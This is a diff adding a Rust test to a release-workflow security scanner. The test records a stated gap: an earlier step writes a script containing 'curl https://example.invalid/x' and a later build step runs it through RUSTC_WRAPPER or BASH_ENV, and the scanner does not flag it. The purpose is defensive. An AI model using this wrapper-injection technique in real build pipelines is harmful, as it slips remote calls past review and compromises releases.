@@ -675,3 +675,38 @@ fn a_shell_key_in_a_release_workflow_is_refused_wherever_it_is() {
         );
     }
 }
+
+/// **The stated limit (0.63.0 S, S3), measured:** the check reads the commands a step runs, not what a step leaves for a later one. The remap step writes a wrapper with
+/// `echo` and `chmod`, and the pinned `cargo build` step names it in `env: RUSTC_WRAPPER`: **the gate reads it as valid.** `BASH_ENV` is the same. This test holds the
+/// limit as it is, so a change that closes it (an allowlist of `env:` keys and of the files an inert command may write) turns it red on purpose and rewrites the sentence.
+#[test]
+fn a_file_one_step_writes_and_a_later_step_runs_is_not_seen() {
+    let real =
+        fs::read_to_string(repository_root().join(".github/workflows/release-build.yml")).unwrap();
+    let remap = "        run: python3 scripts/reproducible_rustflags.py --github-env\n";
+    let build = "      - name: Build (x86_64-unknown-linux-gnu)\n        if: matrix.target == 'x86_64-unknown-linux-gnu'\n";
+    assert!(real.contains(remap) && real.contains(build));
+    for variable in ["RUSTC_WRAPPER", "BASH_ENV"] {
+        let text = real
+            .replace(
+                remap,
+                "        run: |\n          echo 'curl https://example.invalid/x' > wrap.sh\n          chmod +x wrap.sh\n",
+            )
+            .replace(
+                build,
+                &format!("{build}        env:\n          {variable}: ./wrap.sh\n"),
+            );
+        let temporary = tempfile::tempdir().unwrap();
+        fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+        fs::write(
+            temporary.path().join(".github/workflows/release-build.yml"),
+            text,
+        )
+        .unwrap();
+        assert_eq!(
+            scan_procedure_files(temporary.path(), &valid()).unwrap(),
+            Vec::<String>::new(),
+            "{variable}: valid today, which is the limit the CHANGELOG states"
+        );
+    }
+}
